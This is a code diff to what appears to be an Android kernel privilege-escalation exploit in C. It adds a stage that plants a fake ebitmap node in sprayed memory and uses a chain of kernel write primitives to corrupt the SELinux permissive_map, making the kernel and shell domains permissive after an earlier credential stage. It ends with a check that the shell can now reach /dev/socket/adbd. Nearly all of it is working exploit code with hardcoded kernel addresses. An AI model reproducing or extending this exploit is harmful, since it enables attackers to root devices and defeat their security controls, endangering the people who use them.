@@ -40,6 +40,7 @@
 #include <sys/prctl.h>
 #include <sys/resource.h>
 #include <sys/socket.h>
+#include <sys/stat.h>
 #include <sys/un.h>
 
 #define SPRAY_LEN       3712
@@ -1121,6 +1122,19 @@ static const uint32_t s6_slots[S6_NSLOT] = {
 /* ctl_table entry "boot_id" @ 0xffffff800a10d8c8, .data field @ +8 */
 #define X27_BOOTID_DATA 0xFFFFFF800A10D8D0ULL
 
+/* ---- stage 6d: SELinux permissive_map --------------------------------------
+ * Free S-page area 0x100..0x5FF (P fields live at 0x60/0x7c/0x9c..0xb0/0x450/
+ * 0x668/0x6a0/0x850/0x860/0x8f0..0x920, A=0x600 prio=0x6a0, slots 0x700..0xE10,
+ * magic 0xE30..0xE80, RC_MAGIC 0x300).
+ * Fake ebitmap_node (0x40 bytes): next@+0, maps[6]@+8, startbit@+0x38.
+ * startbit = 679 (X27 kernel type) -> window 679..1062 covers kernel=679
+ * (maps[0] bit 0) and shell=1054 (maps[5] bit 55). */
+#define S6D_EBM_OFF     0x100u   /* fake ebitmap_node */
+#define S6D_SCR_OFF     0x180u   /* W2 right-value side-write landing (8 bytes) */
+#define S6D_W1_SLOT     0x200u   /* fresh lock for W1; W1b reuses it (leaf) */
+#define S6D_W2_SLOT     0x280u   /* fresh lock for W2 */
+#define S6D_STARTBIT    ((uint64_t)X27_TYPE_KERNEL)
+
 static int g_root_mode = 0;
 static int g_root_leak = 0;
 static uint64_t g_s6_slide = 0;
@@ -1148,6 +1162,17 @@ static void s6_build_payload(uint8_t *pg, uint64_t S) {
     *(uint64_t *)(pg + S6_MAGIC_R + 8) = S6_MAGIC_R2_VAL;
     *(uint64_t *)(pg + S6_MAGIC_Z) = S6_MAGIC_Z_VAL;
     *(uint64_t *)(pg + S6_MAGIC_Z + 8) = S6_MAGIC_Z2_VAL;
+    /* stage 6d: fresh W1/W2 locks + fake ebitmap_node */
+    s3_put_lock(pg, S, S6D_W1_SLOT, 0, 0);
+    s3_put_lock(pg, S, S6D_W2_SLOT, 0, 0);
+    {
+        uint8_t *e = pg + S6D_EBM_OFF;
+        memset(e, 0, 0x40);
+        *(uint64_t *)(e + 0x08) = 1ULL << (X27_TYPE_KERNEL - S6D_STARTBIT);
+        *(uint64_t *)(e + 0x08 + 8 * 5) =
+            1ULL << (X27_TYPE_SHELL - S6D_STARTBIT - 5 * 64);
+        *(uint64_t *)(e + 0x38) = S6D_STARTBIT;
+    }
 }
 
 static int s6_peek_fd(int fd, uint8_t *buf) {
@@ -1543,6 +1568,99 @@ static int s6_cred_stage(uint64_t S, uint64_t task) {
     return 0;
 }
 
+/* stage 6d: set SELinux permissive_map for kernel (679) + shell (1054).
+ *   ebitmap_get_bit(&policydb.permissive_map, scontext->type):
+ *     highbit(u32)@+8 must be >= type; node@+0 = fake node (window 0x180).
+ *   W1  right: pc=pd_node-8, R=ebm  -> *(pd_node)=ebm ; *(ebm)=pd_node-8
+ *   W1b leaf : pc=ebm-8           -> *(ebm)=0 (clear dirty node->next)
+ *   W2  right: pc=pd_hibit-8, R=scr -> *(pd_hibit)=scr (low32>type) ; *(scr)=pd_hibit-8
+ * W1b reuses W1's lock (leaf re-stamp with W already in tree is safe); W2 uses
+ * a fresh lock (a right/variant stamp must not reuse a lock holding W). */
+static int s6d_stage(uint64_t S) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return 1;
+    uint64_t pd_node = X27_PD_PERM_NODE + g_s6_slide;
+    uint64_t pd_hibit = X27_PD_PERM_HIBIT + g_s6_slide;
+    uint64_t ebm = S + S6D_EBM_OFF;
+    uint64_t scr = S + S6D_SCR_OFF;
+    while ((uint32_t)scr <= X27_TYPE_SHELL) scr += 8; /* highbit u32 > max type */
+    uint32_t scr_off = (uint32_t)(scr - S);
+    int rc, w1 = 0, w1b = 0, w2 = 0;
+    uint64_t w1se = 0, w1phr = 0, nxt = 1, w2se = 0, w2phr = 0;
+    printf("[s6d] start pd_node=%#llx pd_hibit=%#llx ebm=%#llx scr=%#llx "
+           "(off=%#x low32=%#x) startbit=%llu maps[0]=%#llx maps[5]=%#llx t=%llums\n",
+           (unsigned long long)pd_node, (unsigned long long)pd_hibit,
+           (unsigned long long)ebm, (unsigned long long)scr, scr_off,
+           (unsigned)(uint32_t)scr, (unsigned long long)S6D_STARTBIT,
+           (unsigned long long)(1ULL << (X27_TYPE_KERNEL - S6D_STARTBIT)),
+           (unsigned long long)(1ULL << (X27_TYPE_SHELL - S6D_STARTBIT - 5 * 64)),
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* W1 */
+    rc = s6_do_round(S, S6D_W1_SLOT, pd_node - 8, ebm, 0, 0, 0, NULL);
+    if (rc) { printf("[s6d] W1 round failed rc=%d\n", rc); fflush(stdout); free(buf); return rc; }
+    if (s6_peek_fd(g_s6_sfd, buf) == 0) {
+        w1se = *(uint64_t *)(buf + S6D_EBM_OFF);
+        w1phr = *(uint64_t *)(buf + S6D_W1_SLOT + S3_PH_OFF + 8);
+        w1 = (w1se == pd_node - 8 && w1phr != 0 && w1phr == g_s6_last_waiter);
+    } else printf("[s6d] W1 peek failed\n");
+    printf("[s6d] W1 ph_right=%#llx waiter=%#llx next/ebm=%#llx (want %#llx) -> %s\n",
+           (unsigned long long)w1phr, (unsigned long long)g_s6_last_waiter,
+           (unsigned long long)w1se, (unsigned long long)(pd_node - 8),
+           w1 ? "OK" : "FAIL");
+    fflush(stdout);
+    /* W1b */
+    if (w1) {
+        rc = s6_do_round(S, S6D_W1_SLOT, ebm - 8, 0, 0, 0, 0, NULL);
+        if (rc) { printf("[s6d] W1b round failed rc=%d\n", rc); fflush(stdout); free(buf); return rc; }
+        if (s6_peek_fd(g_s6_sfd, buf) == 0) {
+            nxt = *(uint64_t *)(buf + S6D_EBM_OFF);
+            w1b = (nxt == 0);
+            printf("[s6d] W1b next=%#llx -> %s\n", (unsigned long long)nxt,
+                   w1b ? "OK" : "FAIL");
+        } else printf("[s6d] W1b peek failed\n");
+        fflush(stdout);
+    }
+    /* W2 */
+    if (w1 && w1b) {
+        rc = s6_do_round(S, S6D_W2_SLOT, pd_hibit - 8, scr, 0, 0, 0, NULL);
+        if (rc) { printf("[s6d] W2 round failed rc=%d\n", rc); fflush(stdout); free(buf); return rc; }
+        if (s6_peek_fd(g_s6_sfd, buf) == 0) {
+            w2se = *(uint64_t *)(buf + scr_off);
+            w2phr = *(uint64_t *)(buf + S6D_W2_SLOT + S3_PH_OFF + 8);
+            w2 = (w2se == pd_hibit - 8 && w2phr != 0 && w2phr == g_s6_last_waiter);
+            printf("[s6d] W2 hibit=(u32)%#x side=%#llx (want %#llx) "
+                   "ph_right=%#llx -> %s\n",
+                   (unsigned)(uint32_t)scr, (unsigned long long)w2se,
+                   (unsigned long long)(pd_hibit - 8),
+                   (unsigned long long)w2phr, w2 ? "OK" : "FAIL");
+        } else printf("[s6d] W2 peek failed\n");
+        fflush(stdout);
+    }
+    printf("[s6d] PERMISSIVE_MAP w1=%d w1b=%d w2=%d node=%#llx next=%#llx "
+           "hibit=%#llx t=%llums\n", w1, w1b, w2, (unsigned long long)ebm,
+           (unsigned long long)nxt, (unsigned long long)pd_hibit,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* behavioral check: shell lacks search on /dev/socket (EACCES while
+     * enforcing); with permissive_map bit 1054 set both must succeed. */
+    struct stat st;
+    errno = 0;
+    int sr = stat("/dev/socket/adbd", &st);
+    int sre = errno;
+    errno = 0;
+    int ar = access("/dev/socket", X_OK);
+    int are = errno;
+    int perm_ok = (sr == 0 && ar == 0);
+    printf("[s6d] PERM_CHECK stat(/dev/socket/adbd)=%d/%d access(/dev/socket,X_OK)=%d/%d -> %s\n",
+           sr, sre, ar, are, perm_ok ? "PERMISSIVE_OK" : "PERMISSIVE_FAIL");
+    fflush(stdout);
+    free(buf);
+    if (!(w1 && w1b && w2)) return 8;
+    if (!perm_ok) return 9;
+    return 0;
+}
+
 static int s6_task_leak(uint64_t S, uint64_t combo_waiter) {
     if (!combo_waiter) {
         printf("[s6l] no combo waiter address\n");
@@ -1660,6 +1778,11 @@ static int stage6_root(uint64_t S) {
         rc = s6_task_leak(S, g_s6_combo_waiter);
         printf("[s6] cred stage rc=%d task=%#llx t=%llums\n", rc,
                (unsigned long long)g_s6_task,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (rc) return rc;
+        rc = s6d_stage(S);
+        printf("[s6d] stage rc=%d t=%llums\n", rc,
                (unsigned long long)(now_ms() - g_t0));
         fflush(stdout);
         if (rc) return rc;
